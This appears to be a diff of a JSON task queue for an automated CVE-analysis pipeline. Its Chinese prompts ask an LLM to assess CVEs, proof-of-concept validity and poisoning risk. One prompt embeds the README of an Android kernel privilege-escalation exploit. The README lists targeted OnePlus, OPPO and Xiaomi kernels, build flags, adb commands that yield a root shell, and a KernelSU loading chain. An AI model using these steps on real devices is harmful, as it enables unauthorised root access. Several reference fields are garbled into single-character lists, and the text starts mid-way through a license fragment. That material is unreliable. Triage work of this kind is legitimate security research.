appropriate\ncopyright notice and disclaimer of warranty; keep intact all the\nnotices that refer to this License and to the absence of any warranty;\nand give any other recipients of the Program a copy of this License\nalong with the Program.\n\nYou may charge a fee for the physical act of transferring a copy, and\nyou may at your option offer warranty protection in exchange for a fee.\n\n  2. You may modify your copy or copies of the Program or any portion\nof it, thus forming a work based on the Program, and copy and\ndistribute such modifications or work under the terms of Section 1\nabove, provided that you also meet all of these conditions:\n\n    a) You must cause the modified files to carry prominent notices\n    stating that you changed the files and the date of any change.\n\n    b) Yo\n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ",
-    "retry_count": 2,
+    "retry_count": 3,
     "max_retries": 5,
     "priority": 2,
     "status": "pending",
     "error_type": "client_error",
     "last_error": "API返回空结果",
     "created_at": 1796015809.467913,
-    "last_attempt": 1796015826.8376963,
-    "next_attempt": 1796061124.533418,
+    "last_attempt": 1796112650.2871802,
+    "next_attempt": 1796112697.579637,
     "metadata": {},
     "task_id": "task_CVE-2026-98171_1796015809",
     "required_result_fields": [
@@ -1916,15 +1916,15 @@
   {
     "cve_id": "CVE-2026-98260",
     "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-98260\", \"sources\": [\"NVD\", \"OSCS\"], \"descriptions\": [\"In the Linux kernel, the following vulnerability has been resolved:\\n\\nexec: Cleanup POSIX timers right after de_thread()\\n\\nA per-thread CPU timer holds a reference to the PID of the thread it is\\nattached to and, while it is armed, its node is queued in that thread's\\nposix_cputimers. The task is looked up by that PID.\\n\\nWhen a non-leader thread exec()s, de_thread() changes which task owns\\nthat PID. pid_task(timer->it.cpu.pid, PIDTYPE_PID) then returns NULL,\\nbut the node is still queued on tsk, which is alive. timer_lock_sighand()\\ntakes a failed lookup to mean that the node is already dequeued, so it\\nhas nothing to undo.\\n\\nbegin_new_exec() calls posix_cpu_timers_exit(me) right after\\nexec_task_namespaces() and that removes the leftover node, so the state\\nnormally stays invisible. But bprm->point_of_no_return is set before\\nde_thread(), so if unshare_files(), set_mm_exe_file(), exec_mmap() or\\nexec_task_namespaces() fails, the task dies before it gets there.\\nexit_itimers() then frees the k_itimer while its node is still queued,\\nand reaping tsk later erases that freed node from the rbtree.\\n\\nIn short:\\n\\n      the non-leader thread B           the parent\\n\\n  timer_create(CLOCK_THREAD_CPUTIME_ID)\\n  timer_settime()\\n    arm_timer()            // the node is queued on B\\n  execve()\\n    de_thread(B)\\n      exchange_tids(B, leader)  // B's PID now belongs to the leader\\n      release_task(leader)\\n        __exit_signal(leader)\\n          posix_cpu_timers_exit(leader)  // cleans leader's queue, not B's\\n          __unhash_process(leader)  // that PID has no task anymore\\n    exec_mmap()\\n      mmap_read_lock_killable(old_mm)\\n                                kill(B, SIGKILL)\\n      // -EINTR\\n  get_signal()\\n    do_exit()\\n      exit_itimers()\\n        posix_timer_delete()\\n          posix_cpu_timer_del()\\n        posix_timer_unhash_and_free()  // freed while still queued\\n                                wait4()\\n                                  release_task(B)\\n                                    posix_cpu_timers_exit(B)\\n                                      cleanup_timerqueue()\\n                                        timerqueue_del()  // use-after-free\\n\\nMove the POSIX timer cleanup right after de_thread() before any of the\\nlater failure conditions brings the task into do_exit().\\n\\n[ tglx: Move the cleanup right after de_thread() ]\", \"\\u6807\\u9898: Linux\\u5185\\u6838POSIX\\u5b9a\\u65f6\\u5668\\u672c\\u5730\\u6743\\u9650\\u63d0\\u5347\\u6f0f\\u6d1e\"], \"published_date\": \"2026-10-06T09:18:15.040\", \"last_modified_date\": \"2026-11-23T08:17:25.370\", \"cvss_score\": 7.8, \"severity\": \"HIGH\", \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"6\", \"f\", \"1\", \"9\", \"7\", \"7\", \"c\", \"e\", \"a\", \"3\", \"e\", \"8\", \"5\", \"c\", \"d\", \"8\", \"a\", \"b\", \"5\", \"5\", \"f\", \"b\", \"3\", \"3\", \"7\", \"d\", \"3\", \"e\", \"1\", \"7\", \"2\", \"5\", \"f\", \"e\", \"6\", \"1\", \"d\", \"1\", \"c\", \"e\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"7\", \"5\", \"a\", \"a\", \"0\", \"8\", \"b\", \"9\", \"3\", \"c\", \"6\", \"5\", \"7\", \"6\", \"6\", \"0\", \"4\", \"0\", \"f\", \"9\", \"c\", \"a\", \"9\", \"9\", \"f\", \"4\", \"1\", \"a\", \"c\", \"8\", \"5\", \"a\", \"d\", \"2\", \"2\", \"5\", \"9\", \"6\", \"b\", \"6\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"a\", \"c\", \"b\", \"0\", \"3\", \"d\", \"3\", \"8\", \"8\", \"1\", \"8\", \"1\", \"8\", \"5\", \"8\", \"1\", \"0\", \"5\", \"2\", \"9\", \"2\", \"4\", \"a\", \"9\", \"b\", \"b\", \"b\", \"e\", \"9\", \"2\", \"b\", \"8\", \"7\", \"4\", \"1\", \"e\", \"d\", \"4\", \"4\", \"8\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"b\", \"2\", \"a\", \"9\", \"1\", \"2\", \"a\", \"c\", \"5\", \"2\", \"8\", \"7\", \"e\", \"c\", \"6\", \"2\", \"2\", \"8\", \"f\", \"5\", \"c\", \"4\", \"9\", \"f\", \"4\", \"7\", \"6\", \"b\", \"4\", \"e\", \"7\", \"3\", \"1\", \"2\", \"3\", \"a\", \"9\", \"0\", \"f\", \"0\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"d\", \"6\", \"0\", \"2\", \"8\", \"7\", \"7\", \"b\", \"a\", \"f\", \"3\", \"6\", \"c\", \"4\", \"3\", \"c\", \"7\", \"8\", \"8\", \"a\", \"5\", \"f\", \"4\", \"7\", \"2\", \"c\", \"9\", \"7\", \"7\", \"e\", \"0\", \"b\", \"e\", \"4\", \"1\", \"4\", \"0\", \"2\", \"9\", \"f\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"d\", \"9\", \"a\", \"e\", \"4\", \"6\", \"7\", \"e\", \"6\", \"1\", \"7\", \"c\", \"a\", \"2\", \"9\", \"b\", \"8\", \"2\", \"5\", \"4\", \"9\", \"3\", \"a\", \"3\", \"6\", \"2\", \"b\", \"f\", \"0\", \"d\", \"7\", \"5\", \"a\", \"d\", \"5\", \"f\", \"4\", \"a\", \"c\", \"3\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"e\", \"6\", \"a\", \"5\", \"1\", \"4\", \"4\", \"1\", \"9\", \"8\", \"a\", \"5\", \"9\", \"a\", \"4\", \"2\", \"e\", \"c\", \"8\", \"f\", \"1\", \"0\", \"b\", \"0\", \"1\", \"c\", \"5\", \"3\", \"d\", \"d\", \"5\", \"0\", \"a\", \"0\", \"3\", \"1\", \"d\", \"b\", \"5\", \"3\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"f\", \"6\", \"c\", \"9\", \"3\", \"e\", \"8\", \"e\", \"c\", \"a\", \"a\", \"f\", \"1\", \"2\", \"9\", \"5\", \"9\", \"b\", \"7\", \"e\", \"f\", \"6\", \"e\", \"b\", \"6\", \"1\", \"1\", \"3\", \"5\", \"1\", \"0\", \"0\", \"1\", \"d\", \"b\", \"2\", \"f\", \"f\", \"5\", \"d\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n            ## 以下内容是基于此漏洞的搜索结果:\n                [webpage 0 begin] [title] GitHub - villager1314/CVE-2026-98260-Analysis\n [description] Oct 26, 2026 · Contribute to villager1314/CVE-2026-98260-Analysis development by creating an account on GitHub.\n [link] https://github.com/villager1314/CVE-2026-98260-Analysis\n [webpage 0 end]\n[webpage 1 begin] [title] PoC-in-GitHub/2026/CVE-2026-98260.json at master · nomi-sec ...\n [description] Oct 25, 2026 · 📡 PoC auto collect from GitHub. ⚠️ Be careful Malware. - nomi-sec/PoC-in-GitHub\n [link] https://github.com/nomi-sec/PoC-in-GitHub/blob/master/2026/CVE-2026-98260.json\n [webpage 1 end]\n[webpage 2 begin] [title] Linux — PoC exploit for CVE-2026-98260 | Sploitus\n [description] Oct 6, 2026 · All known vulnerabilities by product Linuxmint Linux Kernel Rocky Linux Ubuntu CVSS 7.8 for CVE-2026-98260 7.8 HIGH SEVERITY Version 3.1\n [link] https://sploitus.com/exploit?id=CVE-2026-98260\n [webpage 2 end]\n[webpage 3 begin] [title] CVE-2026-98260 - Exploits & Severity - Feedly\n [description] Oct 6, 2026 · CVE-2026-98260 — posix-cpu-timers UAF Android LPE English 简体中文 Vulnerability Item Value --- --- CVE CVE-2026-98260 Type LPE, use-after-free timerqueue rb-tree erase Target Honor MagicPad3 Pro 13.3 YLP-W00 Android 16 Kernels 6.12.38 MagicOS 10.0.0, 6.12.58 MagicOS 11.0.0.109 / 11.0.0.117 SP4 SELinux Enforcing Mitigations KASLR on; SMEP ...\n [link] https://feedly.com/cve/CVE-2026-98260\n [webpage 3 end]\n[webpage 4 begin] [title] linux-tools — PoC exploit for CVE-2026-98260 | Sploitus\n [description] Nov 14, 2026 · Shark exploit for vivo Y500i enables privilege escalation via a kernel module. (CVE-2026-98260)\n [link] https://sploitus.com/exploit?id=AE608723-7DAE-53D8-B920-03DAD9165175\n [webpage 4 end]\n\n            \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/c05d8e821e9b74ea488895c6d80b82b5/LICENSE\n---\nMIT License\n\nCopyright (c) 2026 zjns\n\nPermission is hereby granted, free of charge, to any person obtaining a copy\nof this software and associated documentation files (the \"Software\"), to deal\nin the Software without restriction, including without limitation the rights\nto use, copy, modify, merge, publish, distribute, sublicense, and/or sell\ncopies of the Software, and to permit persons to whom the Software is\nfurnished to do so, subject to the following conditions:\n\nThe above copyright notice and this permission notice shall be included in all\ncopies or substantial portions of the Software.\n\nTHE SOFTWARE IS PROVIDED \"AS IS\", WITHOUT WARRANTY OF ANY KIND, EXPRESS OR\nIMPLIED, INCLUDING BUT NOT LIMITED TO THE WARRANTIES OF MERCHANTABILITY,\nFITNESS FOR A PARTICULAR PURPOSE AND NONINFRINGEMENT. IN NO EVENT SHALL THE\nAUTHORS OR COPYRIGHT HOLDERS BE LIABLE FOR ANY CLAIM, DAMAGES OR OTHER\nLIABILITY, WHETHER IN AN ACTION OF CONTRACT, TORT OR OTHERWISE, ARISING FROM,\nOUT OF OR IN CONNECTION WITH THE SOFTWARE OR THE USE OR OTHER DEALINGS IN THE\nSOFTWARE.\n\n\n---\n/tmp/c05d8e821e9b74ea488895c6d80b82b5/README.md\n---\n# CVE-2026-98260 Timer LPE\n\nCVE-2026-98260 POSIX CPU timer UAF 提权移植。单个二进制通过运行时匹配 `/proc/version` 自动适配下列内核：\n\n| 内核 | 设备 |\n| --- | --- |\n| `6.12.69-android16-6-g242e1a07f878-ab15865446-4k` | OnePlus PLZ110（SM8850） |\n| `6.6.118-android15-8-g9bc34d5b0c79-abogki537459655-4k` | OnePlus PKX110（SM8650） |\n| `6.1.157-android14-11-o-ga8ed1c96e9fd` | OPPO Find X7（天玑 9300 / Dimensity 9300） |\n| `6.1.157-android14-11-o-g2d576b643492` | OPPO Find X7（天玑 9300 / Dimensity 9300） |\n| `6.1.157-android14-11-g5655d633b31a-mi` | Xiaomi MIX Fold 4 / goku（SM8650） |\n\n两条链：\n\n- `timer`：真实 cred 零写 → `uid=0`、`u:r:shell:s0`（shell 域 root，bset caps）\n- `timer fake`：fake cred（full caps）→ 安装版 KernelSU `libksud.so` late-load\n\n## 状态\n\n| 路径                                     | 结果                                                              |\n| ---------------------------------------- | ----------------------------------------------------------------- |\n| real cred 零写 + `setuid(0)` + `exec sh` | `uid=0`、`u:r:shell:s0`、`ROOT_SHELL_OK`                          |\n| fake cred + `ksud late-load`             | 安装版 `libksud.so`（uapi 6）、`KSU_LOADED`、`su` 为 `u:r:ksu:s0` |\n\n## 环境\n\n- 启动身份：adb/shell（uid 2000，`u:r:shell:s0`），可读 tracefs 与 `/proc/slabinfo`\n- KernelSU manager 已安装（`me.weishu.kernelsu`）时，`fake` 会自动使用其 `lib/arm64/libksud.so`\n\n## 构建\n\nNDK 28.2（aarch64，API 35）：\n\n```sh\ncd timer\nNDK=~/Android/Sdk/ndk/28.2.13676358/toolchains/llvm/prebuilt/linux-x86_64/bin\n$NDK/aarch64-linux-android35-clang -O2 -std=gnu11 -static \\\n    -fno-stack-protector -fno-pic -I. \\\n    -ffunction-sections -fdata-sections timer.c -o timer \\\n    -Wl,--gc-sections -Wl,-s -Wl,--build-id=none \\\n    -Wl,-z,norelro -pthread\n```\n\n## 使用\n\n```sh\nadb push timer /data/local/tmp/timer\nadb shell chmod 755 /data/local/tmp/timer\n\n# 诊断\nadb shell /data/local/tmp/timer ids     # 探测 tracefs page event id\nadb shell /data/local/tmp/timer leak    # 只做 base/cred/task 泄漏，不触发 UAF\n\n# uid-0 shell（真实 cred）\nadb shell /data/local/tmp/timer         # id + context + ROOT_SHELL_OK\nadb shell /data/local/tmp/timer shell   # 交互 sh\n\n# KernelSU（fake cred + 安装版 ksud）—— 前台运行，日志实时显示\nadb shell /data/local/tmp/timer fake\n# 看到 \"[!] fake cred page held; reboot to clean\" 后即可直接关闭终端\n# （park 时已忽略 SIGHUP/SIGINT/SIGTERM，进程继续持有 fake cred 页，不会被 Ctrl-C/断开误杀）\n\n# 若仍需在设备侧留存日志（同时实时显示）：\nadb shell 'cd /data/local/tmp && ./timer fake 2>&1 | tee timer.log'\n```\n\n`fake` 成功标志：\n\n```text\n[ksu] ksud=.../lib/arm64/libksud.so version=ksud 3.3.1-24-g528bafc5 (uapi: 6)\nKSU_LOADED\nkernelsu ... Live\n```\n\n```sh\nadb shell /system/bin/su -c id   # uid=0 ... context=u:r:ksu:s0\n```\n\n## 安全\n\n- 失败 state 会 **park 并持有 zombie**；不要 kill，重启是唯一安全清理\n- `fake` 成功后父进程也会 park，用 socket 持有 fake cred 页\n- 触发 UAF 后不要对 parked 进程 `timeout`/`kill`，否则 init 回收 stale node 可能 panic\n- `park_forever()` 会忽略 `SIGHUP`/`SIGINT`/`SIGQUIT`/`SIGTERM`/`SIGPIPE`，因此前台运行时可安全地用 Ctrl-C 或关闭 adb 终端脱开；真正终止只能靠 `SIGKILL`（或重启）\n- 硬重启后 ksu root 消失，使用 KernelSU 模拟软重启不会导致 ksu root 消失\n\n## 目录\n\n```text\ntimer/timer.c      exploit 主体\ntimer/profiles.h   各内核配置（kprofiles[] 表）\ntimer/timer        静态产物（不纳入版本控制）\ntools/*.c          移植诊断源码\n```\n\n## 目标与移植\n\n所有内核相关常量集中管理在 `timer/profiles.h` 的 `kprofiles[]` 表：`do_timer_create`/`copy_process` call site、`selinux_state`、`panic_on_warn`、cred/task 布局偏移与尺寸、`init_*` 符号、KernelSU KMI 字符串。运行时通过 `/proc/version` 匹配选择对应 profile；cred 布局差异（6.1 的 4 字节 usage vs 6.6/6.12 的 8 字节 usage）与 fake 链是否需要额外 `fake_sgid_euid` 修复也由 profile 标志（`cred_compact` / `need_sgid_euid_fix`）控制。\n\n换内核时用设备的 boot.img/BTF/kallsyms 重新推导常量，新增一行 profile 即可；`tools/` 下的文件用于核对 call site、raw record、timer 泄漏与 8 KiB AF_UNIX 回收通道\n\n## 开源与许可\n\n本项目为开源项目，采用 [MIT License](LICENSE)。借鉴自以下开源项目（各保留其原始许可）：\n\n- `woshigenm/CVE-2026-98260`（MIT）：trigger、real-cred 零写、fake cred/KSU 思路\n- `ghostlock-app`：KernelSU late-load 最终阶段\n- 其他 CVE-2026-98260 移植项目：order-1 回收与触发时序\n\n> 免责声明：本项目仅供安全研究与授权测试使用，请勿用于非法用途。\n\n\n---\n/tmp\n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ",
-    "retry_count": 2,
+    "retry_count": 3,
     "max_retries": 5,
     "priority": 2,
     "status": "pending",
     "error_type": "client_error",
     "last_error": "API返回空结果",
     "created_at": 1796015816.9127197,
-    "last_attempt": 1796015838.9955137,
-    "next_attempt": 1796061123.8659482,
+    "last_attempt": 1796112650.2902157,
+    "next_attempt": 1796112688.261055,
     "metadata": {},
     "task_id": "task_CVE-2026-98260_1796015816",
     "required_result_fields": [
@@ -1953,7 +1953,7 @@
     "last_error": "API返回空结果",
     "created_at": 1796015821.8110626,
     "last_attempt": 1796015838.9996145,
-    "next_attempt": 1796061127.0466897,
+    "next_attempt": 1796112655.6872416,
     "metadata": {},
     "task_id": "task_CVE-2026-138444_1796015821",
     "required_result_fields": [
@@ -1974,15 +1974,15 @@
   {
     "cve_id": "CVE-2026-138163",
     "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-138163\", \"sources\": [\"NVD\", \"OSCS\"], \"descriptions\": [\"Gammu before 1.45.2 contains a heap-based buffer overflow in ReadWAPSettingsEntry() that allows attackers to corrupt heap memory via crafted backup files with excess WAP or MMS settings entries. Attackers can supply a backup with more than four TitleNN keys in a [WAPSettings] or [MMSSettings] section, loaded via convertbackup, restore, or GSM_ReadBackupFile, causing crashes or potential code execution.\", \"\\u6807\\u9898: Gammu\\u5806\\u7f13\\u51b2\\u533a\\u6ea2\\u51fa\\u6f0f\\u6d1e\"], \"published_date\": \"2026-11-28T03:17:08.383\", \"last_modified_date\": \"2026-11-28T03:17:08.383\", \"cvss_score\": 7.8, \"severity\": \"HIGH\", \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"g\", \"a\", \"m\", \"m\", \"u\", \"/\", \"g\", \"a\", \"m\", \"m\", \"u\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"g\", \"a\", \"m\", \"m\", \"u\", \"/\", \"g\", \"a\", \"m\", \"m\", \"u\", \"/\", \"b\", \"l\", \"o\", \"b\", \"/\", \"1\", \".\", \"4\", \"5\", \".\", \"1\", \"/\", \"l\", \"i\", \"b\", \"g\", \"a\", \"m\", \"m\", \"u\", \"/\", \"s\", \"e\", \"r\", \"v\", \"i\", \"c\", \"e\", \"/\", \"b\", \"a\", \"c\", \"k\", \"u\", \"p\", \"/\", \"b\", \"a\", \"c\", \"k\", \"t\", \"e\", \"x\", \"t\", \".\", \"c\", \"#\", \"L\", \"2\", \"8\", \"1\", \"4\", \"-\", \"L\", \"2\", \"8\", \"9\", \"6\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"g\", \"a\", \"m\", \"m\", \"u\", \"/\", \"g\", \"a\", \"m\", \"m\", \"u\", \"/\", \"c\", \"o\", \"m\", \"m\", \"i\", \"t\", \"/\", \"e\", \"0\", \"b\", \"f\", \"2\", \"f\", \"a\", \"0\", \"8\", \"a\", \"7\", \"8\", \"a\", \"f\", \"e\", \"b\", \"d\", \"4\", \"9\", \"3\", \"f\", \"7\", \"f\", \"0\", \"0\", \"e\", \"a\", \"1\", \"2\", \"e\", \"f\", \"9\", \"2\", \"7\", \"6\", \"f\", \"f\", \"5\", \"2\", \"e\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"g\", \"a\", \"m\", \"m\", \"u\", \"/\", \"g\", \"a\", \"m\", \"m\", \"u\", \"/\", \"r\", \"e\", \"l\", \"e\", \"a\", \"s\", \"e\", \"s\", \"/\", \"t\", \"a\", \"g\", \"/\", \"1\", \".\", \"4\", \"5\", \".\", \"2\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"g\", \"a\", \"m\", \"m\", \"u\", \"/\", \"g\", \"a\", \"m\", \"m\", \"u\", \"/\", \"s\", \"e\", \"c\", \"u\", \"r\", \"i\", \"t\", \"y\", \"/\", \"a\", \"d\", \"v\", \"i\", \"s\", \"o\", \"r\", \"i\", \"e\", \"s\", \"/\", \"G\", \"H\", \"S\", \"A\", \"-\", \"v\", \"p\", \"p\", \"j\", \"-\", \"6\", \"q\", \"2\", \"c\", \"-\", \"v\", \"q\", \"7\", \"9\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"v\", \"u\", \"l\", \"n\", \"c\", \"h\", \"e\", \"c\", \"k\", \".\", \"c\", \"o\", \"m\", \"/\", \"a\", \"d\", \"v\", \"i\", \"s\", \"o\", \"r\", \"i\", \"e\", \"s\", \"/\", \"g\", \"a\", \"m\", \"m\", \"u\", \"-\", \"b\", \"e\", \"f\", \"o\", \"r\", \"e\", \"-\", \"1\", \".\", \"4\", \"5\", \".\", \"2\", \"-\", \"h\", \"e\", \"a\", \"p\", \"-\", \"b\", \"u\", \"f\", \"f\", \"e\", \"r\", \"-\", \"o\", \"v\", \"e\", \"r\", \"f\", \"l\", \"o\", \"w\", \"-\", \"v\", \"i\", \"a\", \"-\", \"r\", \"e\", \"a\", \"d\", \"w\", \"a\", \"p\", \"s\", \"e\", \"t\", \"t\", \"i\", \"n\", \"g\", \"s\", \"e\", \"n\", \"t\", \"r\", \"y\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n            ## 以下内容是基于此漏洞的搜索结果:\n                [webpage 0 begin] [title] GitHub - 0xMarcio/pocindex: Search public CVE proof-of ...\n [description] 1 day ago · PoC Index: Search public CVE proof-of-concept exploits from GitHub, Nuclei, ExploitDB, Metasploit and Vulhub, with CVSS, EPSS and CISA KEV context. Find exploits by CVE, vendor, product or keyword. Compare CVSS severity, EPSS exploitation scores and CISA known-exploited status.\n [link] https://github.com/0xMarcio/pocindex\n [webpage 0 end]\n[webpage 1 begin] [title] CVE-2026-138163: Gammu: Gammu before 1.45.2 contains a heap ...\n [description] 2 days ago · CVE-2026-138163: Gammu: Gammu before 1.45.2 contains a heap-based buffer overflow in ReadWAPSettingsEntry () that 